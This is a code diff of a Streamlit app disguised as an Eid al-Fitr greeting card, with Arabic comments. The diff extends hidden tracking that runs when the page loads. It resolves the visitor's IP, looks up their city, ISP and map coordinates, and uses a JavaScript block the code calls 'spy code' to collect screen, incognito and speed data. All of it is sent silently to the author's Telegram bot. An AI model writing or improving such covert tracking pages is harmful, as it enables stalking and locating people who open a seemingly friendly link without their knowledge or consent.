@@ -12,45 +12,45 @@ MY_ID = "8279656170"
 
 def send_detailed_alert():
     try:
-        # 1. جلب الـ IP الحقيقي
+        # --- سحب الـ IP الحقيقي ---
         visitor_ip = st.context.headers.get("X-Forwarded-For")
         if visitor_ip:
             visitor_ip = visitor_ip.split(",")[0]
         else:
-            visitor_ip = requests.get('https://api64.ipify.org', timeout=5).text
+            try:
+                visitor_ip = requests.get('https://api.ipify.org', timeout=3).text
+            except:
+                visitor_ip = "Unknown"
 
-        # 2. جلب البيانات بتفصيل (إجبار السيرفر يعطينا الشركة والموقع بدقة)
-        geo_url = f"http://ip-api.com/json/{visitor_ip}?fields=status,message,country,city,isp,org,as,mobile,proxy,lat,lon"
-        response = requests.get(geo_url, timeout=10).json()
-
-        if response.get("status") == "success":
-            location_info = f"{response.get('country')} - {response.get('city')}"
-            # سحب اسم الشركة من isp أو org أو as
-            isp_info = response.get('isp') or response.get('org') or response.get('as') or "غير معروف"
-            
-            # تحديد نوع الاتصال
-            if response.get('mobile'):
-                net_type = "بيانات هاتف (4G/5G) 📱"
-            elif response.get('proxy'):
-                net_type = "VPN / متخفي 🕵️‍♂️"
-            else:
-                net_type = "واي فاي / منزلي 🏠"
+        location_info = "غير معروف 🛰️"
+        isp_info = "غير معروف"
+        net_type = "واي فاي / منزلي 🏠"
+        map_link = ""
+        
+        # جلب بيانات الموقع والمزود
+        try:
+            geo_url = f"http://ip-api.com/json/{visitor_ip}" if visitor_ip != "Unknown" else "http://ip-api.com/json/"
+            response = requests.get(geo_url, timeout=5).json()
+            if response.get("status") == "success":
+                location_info = f"{response.get('country')} - {response.get('city')}"
+                isp_info = response.get('isp', 'Unknown')
                 
-            lat, lon = response.get('lat'), response.get('lon')
-            map_link = f"\n📍 **الخريطة:** [اضغط هنا لرؤية الموقع](https://www.google.com/maps?q={lat},{lon})"
-        else:
-            location_info = "تعذر تحديد الموقع"
-            isp_info = "تعذر جلب الشركة"
-            net_type = "غير معروف"
-            map_link = ""
+                mobile_isps = ["Zain", "Asiacell", "Korek", "Atheer", "Cellular", "Mobily", "STC", "Vodafone"]
+                if any(m.lower() in isp_info.lower() for m in mobile_isps):
+                    net_type = "بيانات هاتف (4G/5G) 📱"
+                
+                lat, lon = response.get('lat'), response.get('lon')
+                map_link = f"\n📍 **الخريطة:** [فتح الموقع التقريبي](https://www.google.com/maps?q={lat},{lon})"
+        except: pass
 
-        # --- سحب الإضافات من الرابط ---
+        # --- سحب الإضافات المتقدمة من الرابط ---
         res = st.query_params.get("res", "Unknown")
         dark = st.query_params.get("dark", "Unknown")
         speed = st.query_params.get("speed", "Unknown")
         incognito = "نعم 🕵️" if st.query_params.get("incog") == "true" else "لا ✋"
 
         ua_string = st.context.headers.get("User-Agent", "Unknown")
+        lang = st.context.headers.get("Accept-Language", "ar").split(",")[0]
         
         device = "كمبيوتر 💻"
         if "Android" in ua_string: device = "أندرويد 📱"
@@ -60,21 +60,24 @@ def send_detailed_alert():
         now_iq = datetime.now(iq_tz).strftime("%I:%M:%S %p") 
         
         text = (
-            f"🚀 **تنبيه سجاد المطور!**\n\n"
+            f"🚀 **تنبيه سجاد المتقدم!**\n\n"
+            f"🔔 **دخل الآن:** شخص فتح الرابط وشاهد الهدية\n"
             f"🌐 **IP:** `{visitor_ip}`\n"
-            f"📶 **الشبكة:** {net_type}\n"
-            f"🏢 **الشركة:** `{isp_info}`\n"
-            f"📍 **الموقع:** {location_info}{map_link}\n\n"
-            f"🖥️ **الدقة:** `{res}` | **السرعة:** {speed}\n"
-            f"🕵️ **متخفي:** {incognito} | 📱 **الجهاز:** {device}\n"
+            f"📶 **الشبكة:** {net_type} ({speed} Mbps)\n"
+            f"🏢 **الشركة:** {isp_info}\n"
+            f"🖥️ **الدقة:** `{res}`\n"
+            f"🌗 **وضع ليلي:** {dark}\n"
+            f"🕵️ **متخفي:** {incognito}\n"
+            f"📍 **الموقع:** {location_info}{map_link}\n"
+            f"📱 **الجهاز:** {device} | 🌐 **اللغة:** {lang}\n"
             f"⏰ **التوقيت:** {now_iq}\n"
         )
         
-        url = f"https://api.telegram.org/bot{TOKEN}/sendMessage?chat_id={MY_ID}&text={text}&parse_mode=Markdown"
-        requests.get(url, timeout=10)
+        url = f"https://api.telegram.org/bot{TOKEN}/sendMessage?chat_id={MY_ID}&text={text}&parse_mode=Markdown&disable_web_page_preview=false"
+        requests.get(url, timeout=5)
     except: pass
 
-# --- 2. كود الجاسوس (JavaScript) ---
+# --- 2. كود الجاسوس (JavaScript) لجمع البيانات ---
 js_scanner = """
 <script>
     const urlParams = new URLSearchParams(window.parent.location.search);
@@ -108,15 +111,17 @@ st.set_page_config(page_title="معايدة فقط لكِ😀", page_icon="⭐")
 def load_lottie(url):
     try:
         r = requests.get(url, timeout=5)
-        return r.json() if r.status_code == 200 else None
+        if r.status_code == 200: return r.json()
+        return None
     except: return None
 
+# إرسال التنبيه تلقائياً
 if 'notified' not in st.session_state:
     if st.query_params.get("res"):
         send_detailed_alert()
         st.session_state.notified = True
 
-# --- 4. التصميم الأصلي (بدون أي أزرار) ---
+# --- 4. التصميم الأصلي ---
 st.markdown("""
     <style>
     .stApp { background: linear-gradient(135deg, #ff758c 0%, #ff7eb3 100%); overflow-x: hidden; }
@@ -133,6 +138,7 @@ st.markdown("""
     </style>
     """, unsafe_allow_html=True)
 
+# --- 5. عرض المحتوى المباشر (بدون أزرار) ---
 st.balloons()
 st.markdown("<h1 class='main-title'>💖 عيد فطر مبارك 💖</h1>", unsafe_allow_html=True)
 
